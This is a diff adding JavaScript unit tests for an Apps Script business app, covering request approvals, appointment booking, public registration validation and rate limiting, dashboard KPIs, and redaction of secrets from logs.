+  assert.equal(run(`api('requests.decide', { id: '${req.id}', decision: 'Rejected', note: 'too late' })`).error.code, 'CONFLICT');
+  const inbox = ok(run(`api('requests.list', { view: 'inbox' })`));
+  assert.equal(inbox.length, 0, 'decided requests leave the inbox');
+  assert.ok(state.mail[0].htmlBody.includes('&lt;script&gt;'), 'email body escaped');
+  user = 'mgr@example.com';
+  const own = ok(run(`api('requests.submit', { record: { title: 'My leave', type: 'Leave' } })`));
+  assert.equal(run(`api('requests.decide', { id: '${own.id}', decision: 'Approved' })`).error.code, 'FORBIDDEN', 'self-approval blocked');
+  user = 'emp@example.com';
+  const second = ok(run(`api('requests.submit', { record: { title: 'Desk lamp', type: 'Purchase', amount: 900 } })`));
+  user = 'mgr@example.com';
+  assert.equal(run(`api('requests.decide', { id: '${second.id}', decision: 'Rejected' })`).error.details.note, 'Required when rejecting.');
+  user = 'emp@example.com';
+  assert.deepEqual(JSON.parse(JSON.stringify(ok(run(`api('requests.list', { view: 'all' })`)))).map(r => r.requester), ['emp@example.com', 'emp@example.com'], 'viewers only see their own requests');
+});
+
+test('booking: availability excludes calendar events, prevents double booking, cleans up on failure', () => {
+  const { run, state } = fresh();
+  const day = run(`formatDate_(new Date(Date.now() + 2 * 86400000), 'yyyy-MM-dd')`);
+  state.calendarEvents.push({ id: 'busy', title: 'Busy', start: run(`parseDateInput_('${day}T10:00')`), end: run(`parseDateInput_('${day}T11:00')`) });
+  const avail = ok(run(`api('appointments.availability', { date: '${day}', service: 'Follow-up' })`));
+  const at = (hhmm) => avail.slots.find(s => s.label === hhmm);
+  assert.equal(at('10:00 AM').available, false);
+  assert.equal(at('9:00 AM').available, true);
+  const slot = at('2:00 PM');
+  const booked = ok(run(`api('appointments.book', { date: '${day}', service: 'Follow-up', start: '${slot.start}', customerName: 'Ravi' })`));
+  assert.equal(booked.status, 'Confirmed');
+  assert.equal(booked.calendarEventId, undefined, 'hidden field not sent to client');
+  assert.equal(state.calendarEvents.length, 2);
+  const again = run(`api('appointments.book', { date: '${day}', service: 'Follow-up', start: '${slot.start}', customerName: 'Mira' })`);
+  assert.equal(again.error.code, 'CONFLICT');
+  run(`globalThis.__realCreate = Db.create; Db.create = () => { throw new AppError('INTERNAL', 'sheet write failed'); }`);
+  const slot2 = at('4:00 PM');
+  assert.equal(run(`api('appointments.book', { date: '${day}', service: 'Follow-up', start: '${slot2.start}', customerName: 'Zed' })`).ok, false);
+  assert.equal(state.calendarEvents.length, 2, 'orphan calendar event deleted');
+});
+
+test('appointments.range merges sheet rows and calendar busy blocks without titles', () => {
+  const { run, state } = fresh();
+  const day = run(`formatDate_(new Date(Date.now() + 3 * 86400000), 'yyyy-MM-dd')`);
+  state.calendarEvents.push({ id: 'x', title: 'Private: dentist', start: run(`parseDateInput_('${day}T15:00')`), end: run(`parseDateInput_('${day}T16:00')`) });
+  const slot = ok(run(`api('appointments.availability', { date: '${day}', service: 'Follow-up' })`)).slots.find(s => s.available);
+  ok(run(`api('appointments.book', { date: '${day}', service: 'Follow-up', start: '${slot.start}', customerName: 'Ravi' })`));
+  const from = run(`parseDateInput_('${day}').toISOString()`);
+  const to = run(`new Date(parseDateInput_('${day}').getTime() + 86400000).toISOString()`);
+  const res = ok(run(`api('appointments.range', { from: '${from}', to: '${to}' })`));
+  assert.equal(res.appointments.length, 1);
+  assert.equal(res.busy.length, 1, 'the event created for the appointment is not double-counted');
+  assert.equal(res.busy[0].title, undefined, 'calendar titles never reach the client');
+  assert.equal(run(`api('appointments.range', { from: '${from}', to: '2030-01-01T00:00:00Z' })`).error.code, 'VALIDATION');
+});
+
+test('public registration: honeypot, validation, throttle, reference, escaped email', () => {
+  const { run, state } = fresh({ activeUser: '' }); // anonymous visitor of an "execute as me" web app
+  const base = { fullName: '<b>Asha</b>', email: 'asha@example.com', phone: '9876543210', dob: '1990-05-01', program: 'Group sessions', startDate: '2030-01-10', consent: true, goals: ['Better sleep'] };
+  assert.equal(run(`api('registrations.submit', { data: ${JSON.stringify({ ...base, website: 'http://spam' })} })`).error.code, 'VALIDATION');
+  assert.equal(run(`api('registrations.submit', { data: ${JSON.stringify({ ...base, email: 'bad' })} })`).error.details.email, 'Enter a valid email address.');
+  const ok1 = ok(run(`api('registrations.submit', { data: ${JSON.stringify(base)} })`));
+  assert.equal(ok1.reference, 'REG-00001');
+  assert.ok(state.mail[0].htmlBody.includes('&lt;b&gt;Asha'));
+  assert.equal(run(`api('registrations.submit', { data: ${JSON.stringify(base)} })`).error.details.email, 'Already exists.');
+  for (let i = 0; i < 4; i++) run(`api('registrations.submit', { data: ${JSON.stringify(base)} })`);
+  assert.equal(run(`api('registrations.submit', { data: ${JSON.stringify(base)} })`).error.code, 'RATE_LIMIT');
+  assert.equal(run(`api('records.list', { table: 'Registrations' })`).error.code, 'FORBIDDEN', 'anonymous users cannot read registrations');
+});
+
+test('deal activities require an existing deal', () => {
+  const { run } = fresh();
+  const deal = ok(run(`api('records.create', { table: 'Deals', record: { title: 'Team workshop', value: 90000 } })`));
+  ok(run(`api('deals.logActivity', { dealId: '${deal.id}', type: 'Call', note: 'Discovery call' })`));
+  assert.equal(ok(run(`api('deals.activities', { dealId: '${deal.id}' })`)).length, 1);
+  assert.equal(run(`api('deals.logActivity', { dealId: 'nope', note: 'x' })`).error.code, 'NOT_FOUND');
+});
+
+test('dashboard KPIs are not truncated by pagination', () => {
+  const { run } = fresh();
+  run(`Db.createMany('Payments', Array.from({ length: 620 }, (_, i) => ({ customerName: 'P' + i, amount: 10, dueDate: formatDate_(new Date(), 'yyyy-MM-dd'), status: 'Paid', paidAt: new Date() })))`);
+  const d = ok(run(`api('dashboard.kpis', {})`));
+  assert.equal(d.kpis.collected, 6200);
+  assert.equal(d.recent.length, 6);
+});
+
+test('dashboard KPIs: periods, previous period, due vs overdue, goal, by plan, chart days', () => {
+  const { run, state } = fresh();
+  assert.deepEqual(JSON.parse(JSON.stringify(ok(run(`api('dashboard.kpis', { range: '7d' })`)))), { empty: true, days: 7 });
+  const day = (n, t) => run(`formatDate_(new Date(Date.now() + (${n}) * 86400000), 'yyyy-MM-dd')`) + (t ? 'T' + t : '');
+  run(`Db.createMany('Payments', [
+    { customerName: 'A', customerEmail: 'a@example.com', plan: 'Monthly', amount: 100, dueDate: '${day(-1)}', status: 'Paid', paidAt: '${day(-1, '10:00')}', method: 'UPI' },
+    { customerName: 'B', customerEmail: 'b@example.com', plan: 'Quarterly', amount: 300, dueDate: '${day(-3)}', status: 'Paid', paidAt: '${day(-3, '10:00')}', method: 'Card' },
+    { customerName: 'C', customerEmail: 'c@example.com', plan: 'Monthly', amount: 50, dueDate: '${day(-10)}', status: 'Paid', paidAt: '${day(-10, '10:00')}' },
+    { customerName: 'D', customerEmail: 'd@example.com', amount: 70, dueDate: '${day(5)}', status: 'Due' },
+    { customerName: 'E', customerEmail: 'e@example.com', amount: 80, dueDate: '${day(-2)}', status: 'Due' },
+    { customerName: 'E', customerEmail: 'e@example.com', amount: 20, dueDate: '${day(-9)}', status: 'Overdue' }])`);
+  const d = JSON.parse(JSON.stringify(ok(run(`api('dashboard.kpis', { range: '7d' })`))));
+  assert.equal(d.days, 7);
+  assert.equal(d.x.length, 7);
+  assert.equal(d.collectedByDay.length, 7);
+  assert.equal(run(`formatDate_(new Date('${d.x[6]}'), 'yyyy-MM-dd')`), day(0), 'last day is today (project time zone)');
+  assert.deepEqual([d.kpis.collected, d.kpis.collectedPrev], [400, 50]);
+  assert.deepEqual([d.kpis.due, d.kpis.dueCount], [70, 1], 'Due past its date counts as overdue');
+  assert.deepEqual([d.kpis.overdue, d.kpis.overdueCount], [100, 1], 'two overdue invoices, one customer');
+  assert.equal(d.kpis.goal, null, 'no goal set');
+  assert.deepEqual(d.byPlan, [{ plan: 'Quarterly', amount: 300 }, { plan: 'Monthly', amount: 100 }]);
+  assert.equal(d.recent[0].name, 'A');
+  state.scriptProps.set('SETTING_MONTHLY_GOAL', '1500');
+  assert.equal(ok(run(`api('dashboard.kpis', { range: 'mtd' })`)).kpis.goal, 1500);
+});
+
+// ------------------------------------------------------------ Log
+test('Log redacts secrets and caps the sheet', () => {
+  const { run, state } = fresh();
+  run(`Log.info('t', 'hello', { apiKey: 'abc', nested: { Authorization: 'Bearer x', ok: 1 } }); Log.flush();`);
+  const last = state.spreadsheet.getSheetByName('_Logs').toObjects().pop();
+  assert.ok(!last.details.includes('abc') && !last.details.includes('Bearer'));
+  assert.ok(last.details.includes('[REDACTED]'));
+  const sheet = state.spreadsheet.getSheetByName('_Logs');
+  run(`for (let i = 0; i < 5600; i++) Log.buffer_.push([new Date(), 'INFO', 'x', 'm' + i, '', '']); Log.flush();`);
+  assert.ok(sheet.getLastRow() - 1 <= 5000 + 500, 'pruned to the cap');
+});
